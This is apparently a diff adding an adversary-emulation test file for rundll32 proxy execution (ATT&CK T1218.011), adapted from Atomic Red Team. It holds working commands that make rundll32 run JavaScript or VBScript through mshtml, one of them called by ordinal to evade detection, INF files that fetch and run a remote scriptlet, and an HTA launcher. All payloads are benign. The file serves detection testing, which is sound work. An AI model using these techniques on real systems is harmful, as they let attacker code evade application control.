@@ -1,0 +1,1066 @@
+attack_technique: T1218.011
+display_name: 'System Binary Proxy Execution: Rundll32'
+tactics:
+  - stealth
+description: |
+  Adversaries use rundll32.exe, which loads a DLL and calls one of its functions, to run their code under a signed Windows binary. Beyond loading their own DLLs (often with misleading extensions or by ordinal), they abuse exports of Windows DLLs that run scripts (mshtml RunHTMLApplication with javascript: or vbscript:), process INF files (advpack, ieadvpack, setupapi, syssetup) or start programs (url.dll, pcwutl.dll, zipfldr.dll, desk.cpl).
+
+  Most tests here start Calculator or Notepad as a harmless payload; cleanup closes only processes the test started.
+defenses:
+  - Alerting on rundll32 command lines with script protocols, INF exports, URLs or non-DLL files, and on rundll32
+    network connections and child processes.
+  - Application control rules for rundll32 where it is not needed.
+tests:
+  - id: a3685f5b-3236-42b6-b747-19efaf9efbc2
+    name: 'Remote scriptlet run by rundll32 through javascript: and GetObject'
+    description: Makes rundll32 run JavaScript through mshtml's RunHTMLApplication; the script loads a remote scriptlet
+      with GetObject("script:...") and calls its Exec method, which starts Notepad.
+    source:
+      type: art
+      art_guid: 57ba4ce9-ee7a-4f27-9928-3c70c489b59d
+      art_name: Rundll32 execute JavaScript Remote Payload With GetObject
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; The scriptlet URL is pinned to
+        a fixed ART commit; only the Notepad the test started is closed (ART kills every Notepad); cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      file_url:
+        description: Scriptlet to load.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011.sct
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        @echo off
+        rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:#{file_url}").Exec();window.close();
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process notepad, calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Notepad (or Calculator) did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Notepad or Calculator starts from the remote scriptlet.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1218.011" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218.011") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'rundll32.exe with unusual arguments: script protocols (javascript:, vbscript:), mshtml RunHTMLApplication,
+        INF-processing exports (LaunchINFSection, InstallHinfSection, SetupInfObjectInstallAction), url.dll handlers,
+        ordinals, or files without a .dll extension; rundll32 starting scripting engines or making network connections.'
+      false_positives: Control Panel applets and installers use rundll32 legitimately; compare the exports and file
+        paths with the normal ones.
+    references:
+      - https://attack.mitre.org/techniques/T1218/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.011/T1218.011.yaml
+
+  - id: 609f9bc7-dc18-4c4f-9113-4493eaf13ae3
+    name: 'Command run by rundll32 through vbscript: and RunHTMLApplication'
+    description: Makes rundll32 run VBScript through mshtml's RunHTMLApplication export; the script starts Calculator.
+    source:
+      type: art
+      art_guid: 638730e7-7aed-43dc-bf8c-8117f805f5bb
+      art_name: Rundll32 execute VBscript command
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; nothing else changed; cleanup
+        is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      command_to_execute:
+        description: Command the script runs.
+        type: string
+        default: calc.exe
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        @echo off
+        rundll32 vbscript:"\..\mshtml,RunHTMLApplication "+String(CreateObject("WScript.Shell").Run("#{command_to_execute}"),0)
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Calculator did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1218.011" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218.011") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'rundll32.exe with unusual arguments: script protocols (javascript:, vbscript:), mshtml RunHTMLApplication,
+        INF-processing exports (LaunchINFSection, InstallHinfSection, SetupInfObjectInstallAction), url.dll handlers,
+        ordinals, or files without a .dll extension; rundll32 starting scripting engines or making network connections.'
+      false_positives: Control Panel applets and installers use rundll32 legitimately; compare the exports and file
+        paths with the normal ones.
+    references:
+      - https://attack.mitre.org/techniques/T1218/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.011/T1218.011.yaml
+
+  - id: 3940f5d3-c8bd-4f1d-98fd-0c8791baaa06
+    name: 'Command run by rundll32 through vbscript: and mshtml ordinal #135'
+    description: 'Same as the vbscript: test, calling mshtml''s RunHTMLApplication by its ordinal (#135) to avoid
+      detections that look for the export name.'
+    source:
+      type: art
+      art_guid: 32d1cf1b-cbc2-4c09-8d05-07ec5c83a821
+      art_name: Rundll32 execute VBscript command using Ordinal number
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; nothing else changed; cleanup
+        is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      command_to_execute:
+        description: Command the script runs.
+        type: string
+        default: calc.exe
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        @echo off
+        rundll32 vbscript:"\..\mshtml,#135 "+String(CreateObject("WScript.Shell").Run("#{command_to_execute}"),0)
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Calculator did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1218.011" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218.011") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'rundll32.exe with unusual arguments: script protocols (javascript:, vbscript:), mshtml RunHTMLApplication,
+        INF-processing exports (LaunchINFSection, InstallHinfSection, SetupInfObjectInstallAction), url.dll handlers,
+        ordinals, or files without a .dll extension; rundll32 starting scripting engines or making network connections.'
+      false_positives: Control Panel applets and installers use rundll32 legitimately; compare the exports and file
+        paths with the normal ones.
+    references:
+      - https://attack.mitre.org/techniques/T1218/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.011/T1218.011.yaml
+
+  - id: 03dc4c3e-ec1c-4879-b416-afda745d04c4
+    name: INF run with rundll32 advpack.dll,LaunchINFSection
+    description: Runs an INF section with advpack.dll's LaunchINFSection; the INF unregisters scrobj.dll with a remote
+      scriptlet, which starts Calculator.
+    source:
+      type: art
+      art_guid: d91cae26-7fc1-457b-a854-34c8aad48c89
+      art_name: Rundll32 advpack.dll Execution
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; ART's INF is written inline with
+        its scriptlet URL pinned to a fixed ART commit; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        [version]
+        Signature=$chicago$
+        AdvancedINF=2.5
+
+        [DefaultInstall_SingleUser]
+        UnRegisterOCXs=UnRegisterOCXSection
+
+        [UnRegisterOCXSection]
+        %11%\scrobj.dll,NI,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011.sct
+
+        [Strings]
+        AppAct = "SOFTWARE\Microsoft\Connection Manager"
+        ServiceName="AtomicRedTeam"
+        ShortSvcName="ART"
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\T1218.011.inf" -Encoding ASCII
+        @'
+        @echo off
+        rundll32.exe advpack.dll,LaunchINFSection "%TEMP%\simtest-T1218.011\T1218.011.inf",DefaultInstall_SingleUser,1,
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Calculator did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1218.011" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218.011") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'rundll32.exe with unusual arguments: script protocols (javascript:, vbscript:), mshtml RunHTMLApplication,
+        INF-processing exports (LaunchINFSection, InstallHinfSection, SetupInfObjectInstallAction), url.dll handlers,
+        ordinals, or files without a .dll extension; rundll32 starting scripting engines or making network connections.'
+      false_positives: Control Panel applets and installers use rundll32 legitimately; compare the exports and file
+        paths with the normal ones.
+    references:
+      - https://attack.mitre.org/techniques/T1218/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.011/T1218.011.yaml
+
+  - id: 37a3a461-bfdf-45eb-984d-41e2a0a3857a
+    name: INF run with rundll32 ieadvpack.dll,LaunchINFSection
+    description: Same as the advpack test using ieadvpack.dll, Internet Explorer's copy of the same export.
+    source:
+      type: art
+      art_guid: 5e46a58e-cbf6-45ef-a289-ed7754603df9
+      art_name: Rundll32 ieadvpack.dll Execution
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; ART's INF is written inline with
+        its scriptlet URL pinned to a fixed ART commit; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        [version]
+        Signature=$chicago$
+        AdvancedINF=2.5
+
+        [DefaultInstall_SingleUser]
+        UnRegisterOCXs=UnRegisterOCXSection
+
+        [UnRegisterOCXSection]
+        %11%\scrobj.dll,NI,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011.sct
+
+        [Strings]
+        AppAct = "SOFTWARE\Microsoft\Connection Manager"
+        ServiceName="AtomicRedTeam"
+        ShortSvcName="ART"
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\T1218.011.inf" -Encoding ASCII
+        @'
+        @echo off
+        rundll32.exe ieadvpack.dll,LaunchINFSection "%TEMP%\simtest-T1218.011\T1218.011.inf",DefaultInstall_SingleUser,1,
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Calculator did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1218.011" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218.011") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'rundll32.exe with unusual arguments: script protocols (javascript:, vbscript:), mshtml RunHTMLApplication,
+        INF-processing exports (LaunchINFSection, InstallHinfSection, SetupInfObjectInstallAction), url.dll handlers,
+        ordinals, or files without a .dll extension; rundll32 starting scripting engines or making network connections.'
+      false_positives: Control Panel applets and installers use rundll32 legitimately; compare the exports and file
+        paths with the normal ones.
+    references:
+      - https://attack.mitre.org/techniques/T1218/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.011/T1218.011.yaml
+
+  - id: 31f6b2fd-6c0f-4017-a8ac-43865b528268
+    name: INF run with rundll32 syssetup.dll,SetupInfObjectInstallAction
+    description: Runs an INF's DefaultInstall section with syssetup.dll's SetupInfObjectInstallAction; the INF unregisters
+      scrobj.dll with a remote scriptlet, which starts Calculator.
+    source:
+      type: art
+      art_guid: 41fa324a-3946-401e-bbdd-d7991c628125
+      art_name: Rundll32 syssetup.dll Execution
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; ART's INF points its scriptlet
+        at an old T1085 path that no longer exists, so the test failed; this version writes the INF inline pointing
+        at the same scriptlet under its current, pinned path; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        [Version]
+        Signature=$CHICAGO$
+        Provider=test
+        Class=Printer
+
+        [Manufacturer]
+        HuntressLabs=ModelsSection,NTx86,NTia64,NTamd64
+
+        [ModelsSection.NTx86]
+        UnregisterDlls = Squiblydoo
+
+        [ModelsSection.NTia64]
+        UnregisterDlls = Squiblydoo
+
+        [ModelsSection.NTamd64]
+        UnregisterDlls = Squiblydoo
+
+        [DefaultInstall]
+        UnregisterDlls = Squiblydoo
+
+        [Squiblydoo]
+        11,,scrobj.dll,2,60,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011.sct
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\T1218.011_DefaultInstall.inf" -Encoding ASCII
+        @'
+        @echo off
+        rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 "%TEMP%\simtest-T1218.011\T1218.011_DefaultInstall.inf"
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Calculator did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1218.011" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218.011") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'rundll32.exe with unusual arguments: script protocols (javascript:, vbscript:), mshtml RunHTMLApplication,
+        INF-processing exports (LaunchINFSection, InstallHinfSection, SetupInfObjectInstallAction), url.dll handlers,
+        ordinals, or files without a .dll extension; rundll32 starting scripting engines or making network connections.'
+      false_positives: Control Panel applets and installers use rundll32 legitimately; compare the exports and file
+        paths with the normal ones.
+    references:
+      - https://attack.mitre.org/techniques/T1218/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.011/T1218.011.yaml
+
+  - id: 61a25719-d8d4-4df1-a44c-b5cbe16fd1a3
+    name: INF run with rundll32 setupapi.dll,InstallHinfSection
+    description: Same INF run with setupapi.dll's InstallHinfSection.
+    source:
+      type: art
+      art_guid: 71d771cd-d6b3-4f34-bc76-a63d47a10b19
+      art_name: Rundll32 setupapi.dll Execution
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; ART's INF points its scriptlet
+        at an old T1085 path that no longer exists, so the test failed; this version writes the INF inline pointing
+        at the same scriptlet under its current, pinned path; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        [Version]
+        Signature=$CHICAGO$
+        Provider=test
+        Class=Printer
+
+        [Manufacturer]
+        HuntressLabs=ModelsSection,NTx86,NTia64,NTamd64
+
+        [ModelsSection.NTx86]
+        UnregisterDlls = Squiblydoo
+
+        [ModelsSection.NTia64]
+        UnregisterDlls = Squiblydoo
+
+        [ModelsSection.NTamd64]
+        UnregisterDlls = Squiblydoo
+
+        [DefaultInstall]
+        UnregisterDlls = Squiblydoo
+
+        [Squiblydoo]
+        11,,scrobj.dll,2,60,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011.sct
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\T1218.011_DefaultInstall.inf" -Encoding ASCII
+        @'
+        @echo off
+        rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 "%TEMP%\simtest-T1218.011\T1218.011_DefaultInstall.inf"
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Calculator did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1218.011" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218.011") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'rundll32.exe with unusual arguments: script protocols (javascript:, vbscript:), mshtml RunHTMLApplication,
+        INF-processing exports (LaunchINFSection, InstallHinfSection, SetupInfObjectInstallAction), url.dll handlers,
+        ordinals, or files without a .dll extension; rundll32 starting scripting engines or making network connections.'
+      false_positives: Control Panel applets and installers use rundll32 legitimately; compare the exports and file
+        paths with the normal ones.
+    references:
+      - https://attack.mitre.org/techniques/T1218/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.011/T1218.011.yaml
+
+  - id: 24c1923c-c0bf-4ccf-a709-0087360f1795
+    name: HTA and VBScript files opened through rundll32 url.dll
+    description: Opens an HTA with url.dll's OpenURL (mshta runs it and it starts Calculator) and a VBScript with
+      url.dll's FileProtocolHandler (wscript shows a message).
+    source:
+      type: art
+      art_guid: 22cfde89-befe-4e15-9753-47306b37a6e3
+      art_name: Execution of HTA and VBS Files using Rundll32 and URL.dll
+      changes: Processes running before are recorded, so success means the expected new process appeared and cleanup
+        closes only processes the test started (rundll32, the payload, and helpers); the command runs from a .cmd
+        file the test writes, keeping ART's exact command line and a cmd.exe parent; ART's HTA and VBScript are written
+        inline into the work folder; the wscript message box is closed in cleanup; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218.011" | Out-Null
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc, notepad, wscript, mshta, rundll32 -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-T1218.011\before.txt"
+        @'
+        <html>
+        <head>
+        <HTA:APPLICATION ID="AtomicRedTeam">
+        <script language="jscript">
+                var c = "cmd.exe /c calc.exe";
+                new ActiveXObject('WScript.Shell').Run(c);
+        </script>
+        </head>
+        <body>
+        <script>self.close();</script>
+        </body>
+        </html>
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\index.hta" -Encoding ASCII
+        @'
+        WScript.Echo "rundll32 spawned wscript"
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\akteullen.vbs" -Encoding ASCII
+        @'
+        @echo off
+        rundll32.exe url.dll,OpenURL "%TEMP%\simtest-T1218.011\index.hta"
+        rundll32.exe URL.dll,FileProtocolHandler "%TEMP%\simtest-T1218.011\akteullen.vbs"
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218.011\run.cmd" -Encoding ASCII
+        Start-Process -FilePath cmd.exe -ArgumentList '/c', "$env:TEMP\simtest-T1218.011\run.cmd" -WindowStyle Hidden
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 20 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc, wscript -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Calculator or wscript did not start: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator or wscript starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1218.011\before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-T1218.011\before.txt")
